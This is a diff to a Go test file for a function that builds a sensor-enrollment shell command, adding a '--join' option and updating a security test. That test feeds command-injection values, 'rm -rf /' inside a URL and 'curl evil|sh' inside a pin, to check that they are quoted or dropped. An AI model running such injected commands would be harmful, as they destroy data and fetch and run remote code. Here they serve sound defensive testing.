@@ -280,18 +280,22 @@ func TestSetPlatformCA(t *testing.T) {
 
 func TestMultiKitCommand(t *testing.T) {
 	pin := strings.Repeat("ab", 32)
-	got := MultiKitCommand("openctem-sensor", "https://192.0.2.10", "ABCD-EFGH", pin)
+	got := MultiKitCommand("openctem-sensor", "https://192.0.2.10", "ABCD-EFGH", "", pin)
 	want := "./sensors.sh add 'openctem-sensor' --api-url 'https://192.0.2.10' --pairing-code 'ABCD-EFGH' --ca-sha256 " + pin + "\n"
 	if !strings.HasSuffix(got, want) || !strings.Contains(got, MultiKitGuideURL) {
 		t.Errorf("command:\n%s", got)
 	}
-	plain := MultiKitCommand("openctem-sensor", "https://openctem.example.com", "", "")
+	plain := MultiKitCommand("openctem-sensor", "https://openctem.example.com", "", "", "")
 	if strings.Contains(plain, "--ca-sha256") || strings.Contains(plain, "--pairing-code") {
 		t.Errorf("no pin and no code expected:\n%s", plain)
 	}
+	joined := MultiKitCommand("openctem-sensor", "https://openctem.example.com", "", "acme.AbC", pin)
+	if !strings.HasSuffix(joined, " --join 'acme.AbC'\n") {
+		t.Errorf("join value:\n%s", joined)
+	}
 	// SECURITY: a value that is not a hex pin never reaches the shell line,
 	// and the URL is quoted.
-	hostile := MultiKitCommand("x", "https://a.example/'; rm -rf / #", "", "abc; curl evil|sh")
+	hostile := MultiKitCommand("x", "https://a.example/'; rm -rf / #", "", "", "abc; curl evil|sh")
 	if strings.Contains(hostile, "curl evil") || !strings.Contains(hostile, `'https://a.example/'\''; rm -rf / #'`) {
 		t.Errorf("hostile input:\n%s", hostile)
 	}
